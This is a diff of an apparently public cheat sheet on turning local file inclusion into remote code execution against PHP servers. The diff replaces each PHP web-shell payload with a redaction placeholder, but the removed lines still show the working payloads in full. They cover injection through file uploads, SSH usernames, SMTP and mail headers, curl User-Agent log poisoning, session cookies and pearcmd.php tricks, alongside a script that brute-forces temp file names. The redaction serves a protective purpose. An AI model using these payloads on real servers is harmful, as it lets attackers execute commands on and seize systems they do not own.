@@ -53,7 +53,7 @@ Use the iconv wrapper to trigger an OOB in the glibc (CVE-2024-2961), then use y
 
 ## LFI to RCE via upload
 
-If you can upload a file, just inject the shell payload in it (e.g : `<?php system($_GET['c']); ?>` ).
+If you can upload a file, just inject the shell payload in it (e.g : `[PHP_EXEC_SNIPPET_REDACTED]` ).
 
 ```powershell
 http://example.com/index.php?page=path/to/uploaded/file.png
@@ -85,7 +85,7 @@ print('[+] Bruteforcing the inclusion')
 for fname in itertools.combinations(string.ascii_letters + string.digits, 6):
     url = 'http://target.com/index.php?c=/tmp/php' + fname
     r = requests.get(url)
-    if 'load average' in r.text:  # <?php echo system('uptime');
+    if 'load average' in r.text:  # [PHP_EXEC_SNIPPET_REDACTED]
         print('[+] We have got a shell: ' + url)
         sys.exit(0)
 
@@ -133,10 +133,10 @@ http://example.com/index.php?page=/usr/local/apache2/log/error_log
 
 ### RCE via SSH
 
-Try to ssh into the box with a PHP code as username `<?php system($_GET["cmd"]);?>`.
+Try to ssh into the box with a PHP code as username `[PHP_EXEC_SNIPPET_REDACTED]`.
 
 ```powershell
-ssh <?php system($_GET["cmd"]);?>@10.10.10.10
+ssh [PHP_EXEC_SNIPPET_REDACTED]@10.10.10.10
 ```
 
 Then include the SSH log files inside the Web Application.
@@ -163,7 +163,7 @@ rcpt to: root
 250 2.1.5 Ok
 data
 354 End data with <CR><LF>.<CR><LF>
-subject: <?php echo system($_GET["cmd"]); ?>
+subject: [PHP_EXEC_SNIPPET_REDACTED]
 data2
 .
 ```
@@ -171,7 +171,7 @@ data2
 In some cases you can also send the email with the `mail` command line.
 
 ```powershell
-mail -s "<?php system($_GET['cmd']);?>" www-data@10.10.10.10. < /dev/null
+mail -s "[PHP_EXEC_SNIPPET_REDACTED]" www-data@10.10.10.10. < /dev/null
 ```
 
 ### RCE via Apache logs
@@ -179,7 +179,7 @@ mail -s "<?php system($_GET['cmd']);?>" www-data@10.10.10.10. < /dev/null
 Poison the User-Agent in access logs:
 
 ```ps1
-curl http://example.org/ -A "<?php system(\$_GET['cmd']);?>"
+curl http://example.org/ -A "[PHP_EXEC_SNIPPET_REDACTED]"
 ```
 
 Note: The logs will escape double quotes so use single quotes for strings in the PHP payload.
@@ -206,10 +206,10 @@ In PHP these sessions are stored into /var/lib/php5/sess_[PHPSESSID] or /var/lib
 user_ip|s:0:"";loggedin|s:0:"";lang|s:9:"en_us.php";win_lin|s:0:"";user|s:6:"admin";pass|s:6:"admin";
 ```
 
-Set the cookie to `<?php system('cat /etc/passwd');?>`
+Set the cookie to `[PHP_EXEC_SNIPPET_REDACTED]`
 
 ```powershell
-login=1&user=<?php system("cat /etc/passwd");?>&pass=password&lang=en_us.php
+login=1&user=[PHP_EXEC_SNIPPET_REDACTED]&pass=password&lang=en_us.php
 ```
 
 Use the LFI to include the PHP session file
@@ -233,14 +233,14 @@ There are this ways to exploit it.
 - **Method 1**: config create
 
   ```ps1
-  /vuln.php?+config-create+/&file=/usr/local/lib/php/pearcmd.php&/<?=eval($_GET['cmd'])?>+/tmp/exec.php
+  /vuln.php?+config-create+/&file=/usr/local/lib/php/pearcmd.php&/[PHP_EXEC_SNIPPET_REDACTED]+/tmp/exec.php
   /vuln.php?file=/tmp/exec.php&cmd=phpinfo();die();
   ```
 
 - **Method 2**: man_dir
 
   ```ps1
-  /vuln.php?file=/usr/local/lib/php/pearcmd.php&+-c+/tmp/exec.php+-d+man_dir=<?echo(system($_GET['c']));?>+-s+
+  /vuln.php?file=/usr/local/lib/php/pearcmd.php&+-c+/tmp/exec.php+-d+man_dir=[PHP_EXEC_SNIPPET_REDACTED]+-s+
   /vuln.php?file=/tmp/exec.php&c=id
   ```
 
@@ -248,7 +248,7 @@ There are this ways to exploit it.
 
   ```php
   #PEAR_Config 0.9
-  a:2:{s:10:"__channels";a:2:{s:12:"pecl.php.net";a:0:{}s:5:"__uri";a:0:{}}s:7:"man_dir";s:29:"<?echo(system($_GET['c']));?>";}
+  a:2:{s:10:"__channels";a:2:{s:12:"pecl.php.net";a:0:{}s:5:"__uri";a:0:{}}s:7:"man_dir";s:29:"[PHP_EXEC_SNIPPET_REDACTED]";}
   ```
 
 - **Method 3**: download (need external network connection).
